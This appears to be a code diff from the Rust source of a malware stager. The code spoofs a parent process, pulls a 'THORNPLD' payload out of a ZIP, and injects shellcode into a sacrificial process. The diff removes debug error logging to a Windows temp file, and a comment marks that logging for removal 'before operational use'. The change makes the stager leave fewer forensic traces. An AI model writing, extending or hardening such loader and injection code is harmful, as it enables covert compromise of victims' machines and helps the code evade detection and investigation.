@@ -26,10 +26,7 @@ fn main() {
     let ppid_name = unsafe { config::STAGER_CONFIG.ppid_proc() }.to_owned();
     let parent_pid = match ppid_spoof::find_pid(&ppid_name) {
         Some(pid) => pid,
-        None => {
-            let _ = std::fs::write("C:\\Windows\\Temp\\stager_err.txt", b"ppid_spoof failed");
-            return;
-        }
+        None => return,
     };
 
     // Find the ZIP containing the THORNPLD payload.
@@ -68,10 +65,7 @@ fn main() {
         })
     {
         Some(pair) => pair,
-        None => {
-            let _ = std::fs::write("C:\\Windows\\Temp\\stager_err.txt", b"THORNPLD zip not found");
-            return;
-        }
+        None => return,
     };
 
     let len = u32::from_le_bytes(zip_bytes[pos+8..pos+12].try_into().unwrap_or([0;4])) as usize;
@@ -86,9 +80,7 @@ fn main() {
     };
 
     // Stage 3: Spawn sacrificial process with spoofed parent, inject shellcode
-    if let Err(e) = injection::inject(parent_pid, &shellcode) {
-        // DEBUG: write error to temp file — remove before operational use
-        let _ = std::fs::write("C:\\Windows\\Temp\\stager_err.txt", e.as_bytes());
+    if injection::inject(parent_pid, &shellcode).is_err() {
         return;
     }
 
